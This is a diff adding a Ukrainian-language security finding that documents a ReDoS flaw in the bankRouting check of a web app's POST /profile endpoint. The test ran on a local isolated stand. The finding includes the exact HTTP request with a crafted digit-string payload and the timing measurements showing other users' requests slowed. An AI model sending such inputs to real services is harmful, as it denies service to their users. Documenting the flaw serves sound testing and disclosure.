@@ -1,0 +1,19 @@
+V-11. ReDoS у перевірці bankRouting (POST /profile)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:19.170Z
+
+Запит:
+POST /profile HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AooVs_G…
+Content-Type: application/x-www-form-urlencoded
+
+firstName=Test&bankRouting=111111111111111111111111111x
+
+Час обробки залежно від довжини рядка (кожні +2 символи ≈ ×4):
+  bankRouting = "1"×20 + "x": 64 мс
+  bankRouting = "1"×23 + "x": 128 мс
+  bankRouting = "1"×25 + "x": 348 мс
+  bankRouting = "1"×27 + "x": 1240 мс
+
+Паралельний GET /login іншого користувача під час обробки рядка з 28 цифр: 2328 мс (звичайно < 20 мс).
